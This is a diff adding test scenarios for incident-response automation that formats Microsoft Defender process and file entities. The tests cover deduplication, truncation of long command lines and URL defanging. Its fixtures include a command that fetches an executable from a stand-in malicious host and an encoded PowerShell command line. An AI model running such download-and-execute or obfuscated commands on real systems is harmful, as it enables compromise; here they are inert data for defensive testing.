@@ -819,6 +819,28 @@ scenario("endpoint: devices and accounts, and a section with nothing in it is le
     ("sections", lambda run: same(sections(run)[:-1], [("Devices", ["pc01 | pc01.example.com"]), ("Accounts", [ACCOUNT])])),
 ])
 
+# An endpoint incident's entities as Microsoft Defender sends them: an entity once for every alert it
+# appears in, a process with nothing but its process id beside the same process with its command
+# line, and a remote management tool's encoded command line, thousands of characters long.
+FETCH = "cmd.exe /c fetch.exe http://bad.example.net/a.exe"
+REPEATED_PROCESS = {"kind": "Process", "properties": {"processId": "2468", "commandLine": FETCH, "friendlyName": FETCH}}
+NUMBER_ONLY_PROCESS = {"kind": "Process", "properties": {"processId": "2468", "friendlyName": "2468"}}
+ENCODED = "powershell -NoProfile -EncodedCommand " + "cABhAHIAYQBt" * 340
+ENCODED_PROCESS = {"kind": "Process", "properties": {"processId": "4032", "commandLine": ENCODED, "friendlyName": ENCODED}}
+REPEATED_FILE = {"kind": "File", "properties": {"fileName": "fetch.exe", "directory": "C:\\Tools", "friendlyName": "fetch.exe"}}
+AS_DEFENDER_SENDS = [REPEATED_PROCESS, NUMBER_ONLY_PROCESS, REPEATED_FILE, REPEATED_PROCESS, ENCODED_PROCESS, REPEATED_FILE, NUMBER_ONLY_PROCESS, REPEATED_PROCESS]
+
+scenario("endpoint: entities as Microsoft Defender sends them: each line once, no process that is only a number, a long command line cut", "responder-endpoint",
+    envelope(relatedEntities=AS_DEFENDER_SENDS), RAISED, "Succeeded", [
+    ("sections", lambda run: same(sections(run)[:-1], [
+        ("Files", ["fetch.exe | C:\\Tools"]),
+        ("Processes", ["cmd.exe /c fetch.exe hxxp://bad.example.net/a.exe", f"{ENCODED[:500]} ... ({len(ENCODED)} characters)"]),
+    ])),
+    ("the ledger keeps one key for each entity named, and none for the number", lambda run: same(
+        sorted(key.split(":", 1)[0] + ":" + key.split(":", 1)[1][:12] for key in told(run, "HTTP_-_Record_ticket_on_ledger")[1]),
+        ["file:c:/tools|fet", "process:cmd.exe /c f", "process:powershell -"])),
+])
+
 scenario("email: web addresses made safe to read", "responder-email", ENVELOPE, RAISED, "Succeeded", [
     ("sections", lambda run: same(sections(run)[:-1], [("URLs (made safe)", ["hxxp://bad[.]example[.]net/login"])])),
 ])
@@ -2172,6 +2194,17 @@ scenario("alerts and entities that arrived after the ticket opened: each named o
     ("the ledger write carries the row version read under the lease, so it is refused if anything else wrote the row meanwhile", lambda run: same(run.sent("HTTP_-_Record_sync_on_ledger")["headers"]["If-Match"], LEASED_ETAG)),
     ("row", lambda run: same((run.body("HTTP_-_Record_synced")[0]["Stage"], run.body("HTTP_-_Record_synced")[0]["Detail"]),
         ("noted", f"Alerts: 2 to 3; New alerts: 1, new entities: {len(LATE_ENTITIES)}"))),
+])
+
+scenario("processes that arrive late, as Microsoft Defender sends them: named once by command line, a long one cut, and one that is only a number neither named nor counted", "sync",
+    late(*[(entity, None, None) for entity in AS_DEFENDER_SENDS if entity["kind"] == "Process"], alerts=[], count=2),
+    {"HTTP_-_Read_ledger_row": rows(row(**LEDGER)), **TOLD}, "Succeeded", [
+    ("note", lambda run: same(run.gave("Compose_-_Request")["note"].split("\n"), ["The incident changed.",
+        "- New process: cmd.exe /c fetch.exe hxxp://bad.example.net/a.exe",
+        f"- {('New process: ' + ENCODED)[:500]} ... ({len('New process: ' + ENCODED)} characters)"])),
+    ("row", lambda run: same(run.body("HTTP_-_Record_synced")[0]["Detail"], "New alerts: 0, new entities: 2")),
+    ("the ledger gains two keys, and none for the number", lambda run: same(
+        [key[:20] for key in told(run, "HTTP_-_Record_sync_on_ledger")[1][4:]], ["process:cmd.exe /c f", "process:powershell -"])),
 ])
 
 scenario("only an entity arrived: a note that names it, and nothing else", "sync", late(LATE_ENTITIES[3], alerts=[], count=2),
